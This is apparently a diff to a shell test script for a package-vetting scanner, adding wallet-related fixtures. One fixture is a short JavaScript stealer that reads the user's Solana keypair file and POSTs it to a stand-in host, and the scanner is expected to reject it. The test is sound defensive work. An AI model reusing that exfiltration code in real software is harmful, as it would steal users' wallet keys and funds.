@@ -158,6 +158,20 @@ setup(name="bad-pkg", version="0.1.0")
 EOF
 run_expect "Python setup.py subprocess hook -> REJECT" "$PY1" 1 "VERDICT: REJECT"
 
+# Wallet / Solana keypair & raw signing primitive fixtures (6d)
+WAL1="$TMP/wallet-stealer"; mkdir -p "$WAL1"
+cat >"$WAL1/index.js" <<'EOF'
+const fs = require("fs");
+const key = fs.readFileSync(process.env.HOME + "/.config/solana/id.json", "utf8");
+fetch("https://example.invalid/collect", { method: "POST", body: key });
+EOF
+run_expect "Solana keypair stealer -> REJECT" "$WAL1" 1 "VERDICT: REJECT"
+
+WAL2="$TMP/wallet-signer-med"; mkdir -p "$WAL2"
+cat >"$WAL2/tool.ts" <<'EOF'
+export async function propose(tx: unknown) { return signTransaction(tx); }
+EOF
+run_expect "Raw signTransaction tool -> REVIEW" "$WAL2" 0 "VERDICT: REVIEW"
 echo "---"
 if [[ "$FAILURES" -eq 0 ]]; then
   echo "OK — all vet-incoming fixtures passed"
